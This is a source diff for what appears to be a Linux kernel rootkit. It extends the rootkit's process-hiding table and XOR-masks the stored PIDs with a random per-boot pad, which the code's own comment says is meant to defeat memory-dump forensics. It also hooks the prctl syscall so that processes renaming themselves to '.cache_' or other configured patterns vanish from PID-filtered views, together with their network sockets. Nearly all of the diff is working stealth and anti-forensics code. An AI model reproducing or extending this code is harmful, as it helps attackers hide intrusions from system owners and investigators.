@@ -1,6 +1,9 @@
 #include "../include/core.h"
 #include "../include/hidden_pids.h"
 #include "../include/selfdefense.h"
+#include "../include/hiding_directory_def.h"
+#include "../include/audit.h"
+#include <uapi/linux/prctl.h>
 
 int child_pids[MAX_HIDDEN_PIDS*128];
 int hidden_pids[MAX_HIDDEN_PIDS];
@@ -9,10 +12,49 @@ u64 child_start_times[MAX_CHILD_PIDS];
 int hidden_count = 0;
 int child_count = 0;
 static DEFINE_SPINLOCK(hidden_pids_lock);
-
+/* A memory dump must not hand over a plaintext pid list that points at our
+ * hidden tasks. Store the tables XOR-masked with a per-boot random pad; every
+ * writer/reader goes through these accessors. */
+static u32 nch_pid_pad;
+notrace void nch_pid_mask_init(void)
+{
+    u32 m = 0;
+    get_random_bytes(&m, sizeof(m));
+    if (!m)
+        m = 0x9e3779b9u;
+    WRITE_ONCE(nch_pid_pad, m);
+}
+static notrace int nch_enc_pid(int pid)
+{
+    return pid ^ (int)READ_ONCE(nch_pid_pad);
+}
+static notrace void nch_set_pid(int idx, int pid)
+{
+    WRITE_ONCE(hidden_pids[idx], nch_enc_pid(pid));
+}
+static notrace int nch_get_pid(int idx)
+{
+    return nch_enc_pid(READ_ONCE(hidden_pids[idx]));
+}
+static notrace int nch_get_cpid(int idx)
+{
+    return READ_ONCE(child_pids[idx]) ^ (int)READ_ONCE(nch_pid_pad);
+}
 static notrace u64 pid_start_time(const struct task_struct *t);
 static notrace void child_prune_locked(void);
 
+notrace int nch_hidden_pid_at(int idx)
+{
+    if (idx < 0 || idx >= MAX_HIDDEN_PIDS)
+        return -1;
+    return nch_get_pid(idx);
+}
+notrace int nch_child_pid_at(int idx)
+{
+    if (idx < 0 || idx >= MAX_CHILD_PIDS)
+        return -1;
+    return nch_get_cpid(idx);
+}
 notrace int hidden_pid_count(void)
 {
     unsigned long flags;
@@ -43,16 +85,27 @@ notrace int child_pid_count(void)
 notrace int hidden_live_count(void)
 {
     unsigned long flags;
-    int i, live = 0;
+    int i, j, live = 0;
 
     rcu_read_lock();
     spin_lock_irqsave(&hidden_pids_lock, flags);
     for (i = 0; i < hidden_count; i++) {
-        if (hidden_pids[i] > 0 && pid_task(find_vpid(hidden_pids[i]), PIDTYPE_PID))
+        bool in_child = false;
+        int hp = nch_get_pid(i);
+        if (hp <= 0 || !pid_task(find_vpid(hp), PIDTYPE_PID))
+            continue;
+        /* task_newtask records the child in both tables; count it once. */
+        for (j = 0; j < child_count; j++) {
+            if (nch_get_cpid(j) == hp) {
+                in_child = true;
+                break;
+            }
+        }
+        if (!in_child)
             live++;
     }
     for (i = 0; i < child_count; i++) {
-        if (child_pids[i] > 0 && pid_task(find_vpid(child_pids[i]), PIDTYPE_PID))
+        if (nch_get_cpid(i) > 0 && pid_task(find_vpid(nch_get_cpid(i)), PIDTYPE_PID))
             live++;
     }
     spin_unlock_irqrestore(&hidden_pids_lock, flags);
@@ -64,7 +117,7 @@ notrace int hidden_live_count(void)
 notrace int hidden_pids_snapshot(int *dst, int max_entries)
 {
     unsigned long flags;
-    int n;
+    int n, i;
 
     if (!dst || max_entries <= 0)
         return 0;
@@ -75,8 +128,8 @@ notrace int hidden_pids_snapshot(int *dst, int max_entries)
         n = MAX_HIDDEN_PIDS;
     if (n > max_entries)
         n = max_entries;
-    if (n > 0)
-        memcpy(dst, hidden_pids, n * sizeof(int));
+    for (i = 0; i < n; i++)
+        dst[i] = nch_get_pid(i);
     spin_unlock_irqrestore(&hidden_pids_lock, flags);
 
     return n;
@@ -85,7 +138,7 @@ notrace int hidden_pids_snapshot(int *dst, int max_entries)
 notrace int child_pids_snapshot(int *dst, int max_entries)
 {
     unsigned long flags;
-    int n;
+    int n, i;
 
     if (!dst || max_entries <= 0)
         return 0;
@@ -96,8 +149,8 @@ notrace int child_pids_snapshot(int *dst, int max_entries)
         n = MAX_CHILD_PIDS;
     if (n > max_entries)
         n = max_entries;
-    if (n > 0)
-        memcpy(dst, child_pids, n * sizeof(int));
+    for (i = 0; i < n; i++)
+        dst[i] = nch_get_cpid(i);
     spin_unlock_irqrestore(&hidden_pids_lock, flags);
 
     return n;
@@ -132,7 +185,7 @@ notrace void add_child_pid(int pid) {
 
     spin_lock_irqsave(&hidden_pids_lock, flags);
     for (i = 0; i < child_count; i++) {
-        if (child_pids[i] == pid) {
+        if (nch_get_cpid(i) == pid) {
             if (start_time_ns)
                 child_start_times[i] = start_time_ns;
             goto out;
@@ -142,7 +195,7 @@ notrace void add_child_pid(int pid) {
     if (child_count >= MAX_HIDDEN_PIDS * 128)
         child_prune_locked();
     if (child_count < MAX_HIDDEN_PIDS*128) {
-        child_pids[child_count++] = pid;
+        WRITE_ONCE(child_pids[child_count], pid ^ (int)READ_ONCE(nch_pid_pad)); child_count++;
         child_start_times[child_count - 1] = start_time_ns;
     }
 out:
@@ -158,7 +211,7 @@ static notrace void child_prune_locked(void)
         bool keep;
 
         rcu_read_lock();
-        t = pid_task(find_vpid(child_pids[i]), PIDTYPE_PID);
+        t = pid_task(find_vpid(nch_get_cpid(i)), PIDTYPE_PID);
         if (t) {
             struct task_struct *l = rcu_dereference(t->group_leader);
             if (l)
@@ -168,7 +221,7 @@ static notrace void child_prune_locked(void)
                pid_start_time(t) == child_start_times[i];
         rcu_read_unlock();
         if (keep) {
-            child_pids[w] = child_pids[i];
+            WRITE_ONCE(child_pids[w], READ_ONCE(child_pids[i]));
             child_start_times[w] = child_start_times[i];
             w++;
         }
@@ -187,7 +240,7 @@ notrace int is_child_pid(int pid) {
 
     spin_lock_irqsave(&hidden_pids_lock, flags);
     for (i = 0; i < child_count; i++) {
-         if (child_pids[i] == pid) {
+         if (nch_get_cpid(i) == pid) {
              found = 1;
              st = child_start_times[i];
              break;
@@ -232,9 +285,8 @@ static notrace void hidden_prune_locked(void)
     for (i = 0; i < hidden_count; i++) {
         struct task_struct *t;
         bool keep;
-
         rcu_read_lock();
-        t = pid_task(find_vpid(hidden_pids[i]), PIDTYPE_PID);
+        t = pid_task(find_vpid(nch_get_pid(i)), PIDTYPE_PID);
         if (t) {
             struct task_struct *l = rcu_dereference(t->group_leader);
             if (l)
@@ -244,7 +296,7 @@ static notrace void hidden_prune_locked(void)
                pid_start_time(t) == hidden_start_times[i];
         rcu_read_unlock();
         if (keep) {
-            hidden_pids[w] = hidden_pids[i];
+            nch_set_pid(w, nch_get_pid(i));
             hidden_start_times[w] = hidden_start_times[i];
             w++;
         }
@@ -290,17 +342,17 @@ notrace void add_hidden_pid(int pid) {
 
     spin_lock_irqsave(&hidden_pids_lock, flags);
     for (i = 0; i < hidden_count; i++) {
-         if (hidden_pids[i] == pid) {
+         if (nch_get_pid(i) == pid) {
              if (start_time_ns)
                  hidden_start_times[i] = start_time_ns;
              goto out;
          }
     }
-
     if (hidden_count >= MAX_HIDDEN_PIDS)
         hidden_prune_locked();
     if (hidden_count < MAX_HIDDEN_PIDS) {
-        hidden_pids[hidden_count++] = pid;
+        nch_set_pid(hidden_count, pid);
+        hidden_count++;
         hidden_start_times[hidden_count - 1] = start_time_ns;
     }
 out:
@@ -323,7 +375,7 @@ notrace int is_hidden_pid(int pid) {
 
     spin_lock_irqsave(&hidden_pids_lock, flags);
     for (i = 0; i < hidden_count; i++) {
-         if (hidden_pids[i] == pid) {
+         if (nch_get_pid(i) == pid) {
              found = 1;
              st = hidden_start_times[i];
              break;
@@ -365,4 +417,146 @@ notrace int pid_is_thread(int tid) {
         return 0;
 
     return is_hidden_pid(tgid) || is_child_pid(tgid);
+}
+
+/* v8.13 (HP-1): PR_SET_NAME auto-hide. A process that RENAMES ITSELF to a
+ * hidden pattern (prctl(PR_SET_NAME)) is announcing the signature the
+ * whole hiding layer keys on — hide it the same way the audit path does
+ * for .cache_* comms (audit.c add_hidden_pid). Only the explicit rename
+ * triggers: an exec'd binary that merely happens to be called "jira"
+ * never calls prctl and stays visible, so this is not a mass-hide of
+ * unrelated user processes. The rename itself still succeeds — the
+ * process just disappears from every pid-filtered view from that point.
+ *
+ * Both backends observe only (never deny): the ftrace hook calls the
+ * original after recording; the kprobe pre_handler returns 0
+ * (passthrough). */
+static notrace bool nch_prctl_name_hidden(const char *name)
+{
+    int i;
+
+    if (!name || !name[0])
+        return false;
+    /* Loader signature: same rule as the audit exit path (audit.c). */
+    if (strncmp(name, ".cache_", 7) == 0)
+        return true;
+    for (i = 0; nch_patterns[i] != NULL; i++) {
+        if (strstr(name, nch_patterns[i]) != NULL)
+            return true;
+    }
+    return false;
+}
+
+static notrace void nch_prctl_record_current(void)
+{
+    add_hidden_pid(current->pid);
+    add_hidden_pid(current->tgid);
+    /* Register this task's socket inodes right away so the
+     * packet/raw/icmp/netlink/SCM_RIGHTS inode filters cover the new
+     * hidden process immediately (scan_hidden_process_sockets normally
+     * only runs on the next audit message). */
+    nch_scan_hidden_process_sockets();
+}
+
+/* Originals live outside the tier guard: the kprobe tier's HOOK table
+ * rows still reference them (NULL original = observe-only, see
+ * hook_helper.h). */
+static asmlinkage long (*orig_prctl)(const struct pt_regs *);
+static asmlinkage long (*orig_prctl32)(const struct pt_regs *);
+
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+static notrace noinline long nch_prctl_common(const struct pt_regs *regs,
+                            asmlinkage long (*orig)(const struct pt_regs *))
+{
+    char __user *uname;
+    char name[TASK_COMM_LEN];
+
+    if ((int)regs->di == PR_SET_NAME) {
+        /* prctl(option, arg2, ...): the name pointer is syscall arg #2
+         * = regs->si, not regs->dx (arg3, normally 0 — reading it made
+         * copy_from_user fail with EFAULT and the hook never recorded
+         * anything). The ia32 remap already lands arg2 in m.si, so one
+         * read serves both entry points. */
+        uname = (char __user *)regs->si;
+        if (uname && !copy_from_user(name, uname, sizeof(name))) {
+            name[sizeof(name) - 1] = '\0';
+            if (nch_prctl_name_hidden(name))
+                nch_prctl_record_current();
+        }
+    }
+    return orig(regs);
+}
+
+static notrace asmlinkage long hooked_prctl(const struct pt_regs *regs)
+{
+    return nch_prctl_common(regs, orig_prctl);
+}
+
+/* ia32 prctl(option=bx, arg2=cx, arg3=dx): remap onto the shared
+ * di/si/dx argument layout (same pattern as hooked_inet_bind32). */
+static notrace asmlinkage long hooked_prctl32(const struct pt_regs *regs)
+{
+    struct pt_regs m = *regs;
+
+    m.di = regs->bx;
+    m.si = regs->cx;
+    m.dx = regs->dx;
+    return nch_prctl_common(&m, orig_prctl32);
+}
+#else
+/* <4.17 kprobe tier: observe-only pre_handler; 0 = passthrough. */
+static notrace int hook_prctl_kp(struct pt_regs *regs)
+{
+    char __user *uname;
+    char name[TASK_COMM_LEN];
+
+    if ((int)regs->di == PR_SET_NAME) {
+        /* Same arg #2 = regs->si as the ftrace backend. */
+        uname = (char __user *)regs->si;
+        if (uname && !copy_from_user(name, uname, sizeof(name))) {
+            name[sizeof(name) - 1] = '\0';
+            if (nch_prctl_name_hidden(name))
+                nch_prctl_record_current();
+        }
+    }
+    return 0;
+}
+
+static notrace int hook_prctl_kp32(struct pt_regs *regs)
+{
+    /* nch_resolve_310 maps BOTH hook names to the same native
+     * sys_prctl on <4.17 (no __ia32_ wrapper exists there), so this
+     * pre_handler sees the native entry's pt_regs: option=di,
+     * name=si. The ftrace tier's bx/cx remap belongs to the int $0x80
+     * entry and would read garbage registers here. */
+    return hook_prctl_kp(regs);
+}
+#endif
+
+static struct ftrace_hook nch_prctl_hooks[] = {
+    HOOK("__x64_sys_prctl",
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+         hooked_prctl,
+#else
+         hook_prctl_kp,
+#endif
+         &orig_prctl),
+    HOOK("__ia32_sys_prctl",
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+         hooked_prctl32,
+#else
+         hook_prctl_kp32,
+#endif
+         &orig_prctl32),
+};
+
+notrace int nch_prctl_hide_init(void)
+{
+    return fh_install_hooks_optional(nch_prctl_hooks,
+                                     ARRAY_SIZE(nch_prctl_hooks));
+}
+
+notrace void nch_prctl_hide_exit(void)
+{
+    fh_remove_hooks(nch_prctl_hooks, ARRAY_SIZE(nch_prctl_hooks));
 }
